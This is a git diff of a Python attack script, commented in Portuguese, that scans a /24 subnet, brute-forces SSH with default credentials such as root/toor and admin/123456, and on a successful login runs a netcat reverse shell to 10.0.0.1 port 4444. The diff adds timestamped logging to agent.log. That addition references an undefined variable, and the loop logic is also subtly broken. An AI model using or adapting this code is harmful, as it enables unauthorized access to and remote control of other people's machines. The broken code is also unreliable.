@@ -5,14 +5,20 @@ from datetime import datetime
 from icmplib import ping
 #from router_login import usernames, passwords - não vamo usar isso por enquanto
 
-
+# realiza o brute force SSH em um host específico
 def ssh_brute_force(host, username, password):
     for password in passwordList:
         try:
             client = paramiko.SSHClient()
             client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
             client.connect(host, username=username, password=password)
-            print(f"Autenticação SSH bem-sucedida! Usuário: {username}, Senha: {password}")
+            
+            horario = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
+
+            with open("agent.log", "a", encoding="utf-8") as arquivo:
+                arquivo.write(f"[{horario}] {mensagem}\n")
+            
+            print(f"Autenticação SSH bem-sucedida! Usuário: {username}, Senha: {password} às {horario}")
 
             comandoReverse = "mkfifo /tmp/f; cat /tmp/f | bash -i 2>&1 | nc 10.0.0.1 4444 > /tmp/f"
             stdin, stdout, stderr = client.exec_command(comandoReverse)
@@ -22,7 +28,7 @@ def ssh_brute_force(host, username, password):
             continue
         return None, None
 
-def scan_network(network):
+def scanNetwork(network):
     faixaIP = [network + "." + str(i) for i in range(1, 255)]
     username = ["admin", "root", "user"]
     wordList = ["admin", "password", "123456", "root", "toor", "guest"]
@@ -41,13 +47,6 @@ def scan_network(network):
 #     for username in usernames:
 #         for password in passwords:
 #             yield username, password
-
-# def registrar_evento(mensagem):
-#     """Registra eventos recebidos pelo agente"""
-#     horario = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
-
-#     with open("agent.log", "a", encoding="utf-8") as arquivo:
-#         arquivo.write(f"[{horario}] {mensagem}\n")
 
 
 # def conectar_servidor():
